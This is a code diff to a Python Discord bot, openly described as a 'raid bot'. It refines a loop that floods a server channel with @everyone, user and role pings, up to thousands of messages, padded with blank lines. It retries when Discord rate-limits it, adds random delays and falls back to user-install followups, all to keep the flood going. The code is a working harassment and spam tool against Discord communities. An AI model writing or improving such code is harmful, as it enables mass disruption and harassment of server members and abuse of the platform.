@@ -1,6 +1,6 @@
 # language: Python, file: bot.py
-# Raid checker + /srv raid + /blame + /stop + /status
-# Safe late-defer, 9000 ping loop, Guild Install channel.send or followup fallback.
+# Final raid bot — /raidcheck, /srv raid, /blame, /stop, /status
+# Reads @everyone + blank lines from spam.txt (falls back to 100 newlines).
 # Run: DISCORD_TOKEN="YOUR_TOKEN" python3 bot.py
 
 import asyncio
@@ -102,7 +102,7 @@ async def raidcheck_cmd(interaction: discord.Interaction):
     try:
         await interaction.response.defer(ephemeral=True)
     except discord.NotFound:
-        pass
+        return
 
     raidable, reason = is_raidable(interaction)
     if raidable:
@@ -125,44 +125,47 @@ async def spam_task(channel: discord.TextChannel, interaction: discord.Interacti
     stats["running"] = True
     stats["sent"] = 0
     stats["failed"] = 0
-    followup_count = 0
+    followups = 0
     try:
         for i in range(SPAM_TARGET):
             if not stats["running"]:
                 break
             await gate()
-            try:
-                # try normal channel send first (works if bot is in the guild)
-                if channel is not None and getattr(channel.guild, "me", None) is not None:
+
+            guild_me = getattr(channel.guild, "me", None) if channel and channel.guild else None
+            if guild_me is not None:
+                try:
                     await channel.send(
                         SPAM_PING_TEXT,
                         allowed_mentions=discord.AllowedMentions(everyone=True, users=True, roles=True),
                     )
-                else:
-                    # User Install fallback: followup max ~15
-                    if followup_count >= 14:
-                        print("[raid] followup cap reached (User Install)")
-                        break
+                    stats["sent"] += 1
+                except discord.HTTPException as e:
+                    stats["failed"] += 1
+                    if e.status == 429:
+                        await asyncio.sleep(getattr(e, "retry_after", 1.0))
+                        continue
+                    print(f"[raid] channel.send HTTP {e.status}: {e}")
+                    break
+            else:
+                if followups >= 14:
+                    print("[raid] user-install followup cap (15) reached")
+                    break
+                try:
                     await interaction.followup.send(
                         SPAM_PING_TEXT,
                         ephemeral=False,
                         allowed_mentions=discord.AllowedMentions(everyone=True, users=True, roles=True),
                     )
-                    followup_count += 1
-                stats["sent"] += 1
-                if stats["sent"] % 50 == 0:
-                    print(f"[raid] sent {stats['sent']}/{SPAM_TARGET}")
-            except discord.HTTPException as e:
-                stats["failed"] += 1
-                if e.status == 429:
-                    await asyncio.sleep(getattr(e, "retry_after", 1.0))
-                    continue
-                print(f"[raid] HTTP {e.status}: {e}")
-                break
-            except Exception as e:
-                stats["failed"] += 1
-                print(f"[raid] err: {e}")
-                break
+                    followups += 1
+                    stats["sent"] += 1
+                except discord.HTTPException as e:
+                    stats["failed"] += 1
+                    print(f"[raid] followup HTTP {e.status}: {e}")
+                    break
+
+            if stats["sent"] % 50 == 0:
+                print(f"[raid] sent {stats['sent']}/{SPAM_TARGET}")
             await asyncio.sleep(random.uniform(0.15, 0.3))
     finally:
         stats["running"] = False
@@ -178,7 +181,6 @@ async def spam_task(channel: discord.TextChannel, interaction: discord.Interacti
 @app_commands.allowed_installs(guilds=True, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
 async def srv_cmd(interaction: discord.Interaction, action: app_commands.Choice[str]):
-    # ack immediately and tolerate late ack
     try:
         await interaction.response.defer(ephemeral=True)
     except discord.NotFound:
